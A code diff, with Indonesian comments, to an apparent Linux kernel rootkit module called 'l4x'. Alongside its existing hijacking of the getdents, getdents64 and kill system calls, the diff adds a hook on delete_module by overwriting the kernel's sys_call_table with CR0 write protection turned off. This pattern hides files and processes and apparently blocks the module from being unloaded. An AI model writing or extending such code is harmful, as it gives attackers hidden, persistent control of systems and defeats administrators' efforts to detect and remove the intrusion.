@@ -25,9 +25,11 @@ static unsigned long *g_table;             /* alamat sys_call_table */
 #if L4X_OLD_ARGS
 typedef long (*l4x_fn_gd)(unsigned int, char __user *, unsigned int);
 typedef long (*l4x_fn_kill)(int, int);
-static l4x_fn_gd    g_orig_gd;
-static l4x_fn_gd    g_orig_getdents;
-static l4x_fn_kill g_orig_kill;
+typedef long (*l4x_fn_delmod)(const char __user *, unsigned int);
+static l4x_fn_gd      g_orig_gd;
+static l4x_fn_gd      g_orig_getdents;
+static l4x_fn_kill    g_orig_kill;
+static l4x_fn_delmod  g_orig_delmod;
 
 long l4x_call_orig_getdents64(unsigned int fd, char __user *dirp, unsigned int count)
 {
@@ -41,11 +43,16 @@ long l4x_call_orig_kill(int pid, int sig)
 {
 	return g_orig_kill(pid, sig);
 }
+long l4x_call_orig_delete_module(const char __user *name, unsigned int flags)
+{
+	return g_orig_delmod(name, flags);
+}
 #else
 typedef long (*l4x_fn_ptregs)(const struct pt_regs *);
 static l4x_fn_ptregs g_orig_getdents64;
 static l4x_fn_ptregs g_orig_getdents;
 static l4x_fn_ptregs g_orig_kill;
+static l4x_fn_ptregs g_orig_delmod;
 
 long l4x_call_orig_getdents64(const struct pt_regs *regs)
 {
@@ -58,6 +65,10 @@ long l4x_call_orig_getdents(const struct pt_regs *regs)
 long l4x_call_orig_kill(const struct pt_regs *regs)
 {
 	return g_orig_kill(regs);
+}
+long l4x_call_orig_delete_module(const struct pt_regs *regs)
+{
+	return g_orig_delmod(regs);
 }
 #endif
 
@@ -88,7 +99,8 @@ int l4x_hooks_init(void)
 	g_orig_gd       = (l4x_fn_gd)g_table[__NR_getdents64];
 	g_orig_getdents = (l4x_fn_gd)g_table[__NR_getdents];
 	g_orig_kill     = (l4x_fn_kill)g_table[__NR_kill];
-	if (!g_orig_gd || !g_orig_getdents || !g_orig_kill) {
+	g_orig_delmod   = (l4x_fn_delmod)g_table[__NR_delete_module];
+	if (!g_orig_gd || !g_orig_getdents || !g_orig_kill || !g_orig_delmod) {
 		pr_err("l4x: entri syscall asli tidak valid\n");
 		g_table = NULL;
 		return -ENOENT;
@@ -97,7 +109,9 @@ int l4x_hooks_init(void)
 	g_orig_getdents64 = (l4x_fn_ptregs)g_table[__NR_getdents64];
 	g_orig_getdents   = (l4x_fn_ptregs)g_table[__NR_getdents];
 	g_orig_kill       = (l4x_fn_ptregs)g_table[__NR_kill];
-	if (!g_orig_getdents64 || !g_orig_getdents || !g_orig_kill) {
+	g_orig_delmod     = (l4x_fn_ptregs)g_table[__NR_delete_module];
+	if (!g_orig_getdents64 || !g_orig_getdents || !g_orig_kill ||
+	    !g_orig_delmod) {
 		pr_err("l4x: entri syscall asli tidak valid\n");
 		g_table = NULL;
 		return -ENOENT;
@@ -109,11 +123,12 @@ int l4x_hooks_init(void)
 	g_table[__NR_getdents64] = (unsigned long)l4x_sys_getdents64;
 	g_table[__NR_getdents]   = (unsigned long)l4x_sys_getdents;
 	g_table[__NR_kill]       = (unsigned long)l4x_sys_kill;
+	g_table[__NR_delete_module] = (unsigned long)l4x_sys_delete_module;
 	cr0_wp_set(true);
 	preempt_enable();
 	asm volatile("" ::: "memory");   /* dorong perubahan ke TLB */
 
-	pr_info("l4x: sys_call_table dipasang (getdents + getdents64 + kill)\n");
+	pr_info("l4x: sys_call_table dipasang (getdents + kill + delete_module)\n");
 	return 0;
 }
 
@@ -127,10 +142,12 @@ void l4x_hooks_exit(void)
 	g_table[__NR_getdents64] = (unsigned long)g_orig_gd;
 	g_table[__NR_getdents]   = (unsigned long)g_orig_getdents;
 	g_table[__NR_kill]       = (unsigned long)g_orig_kill;
+	g_table[__NR_delete_module] = (unsigned long)g_orig_delmod;
 #else
 	g_table[__NR_getdents64] = (unsigned long)g_orig_getdents64;
 	g_table[__NR_getdents]   = (unsigned long)g_orig_getdents;
 	g_table[__NR_kill]       = (unsigned long)g_orig_kill;
+	g_table[__NR_delete_module] = (unsigned long)g_orig_delmod;
 #endif
 	cr0_wp_set(true);
 	preempt_enable();
